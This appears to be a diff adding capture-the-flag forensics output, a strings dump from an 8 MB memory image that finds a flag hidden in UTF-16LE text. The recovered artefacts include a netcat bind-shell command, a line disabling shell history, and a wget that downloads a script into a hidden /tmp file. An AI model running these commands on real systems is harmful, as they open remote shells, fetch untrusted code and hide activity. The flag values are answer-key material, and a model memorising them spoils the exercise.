@@ -1,0 +1,11 @@
+    image: 8 MB
+[*] ASCII strings: process command lines, environment, shell history, but no flag
+    0x0010046  nc -lvnp 4444 -e /bin/bash
+    0x02a302f  HISTFILE=/dev/null
+    0x03b1200  wget http://203.0.113.50/x.sh -O /tmp/.x
+    0x06e0000  CTF{this_is_a_decoy_not_the_flag}
+    ASCII 'FLAG{' hits: 0
+[*] UTF-16LE strings (what `strings -el` shows)
+    0x04c4000  C:\Users\victim\Desktop\passwords.xlsx
+    0x05d2000  Clipboard: FLAG{wide_strings_hide_from_strings}
+[+] FLAG: FLAG{wide_strings_hide_from_strings}
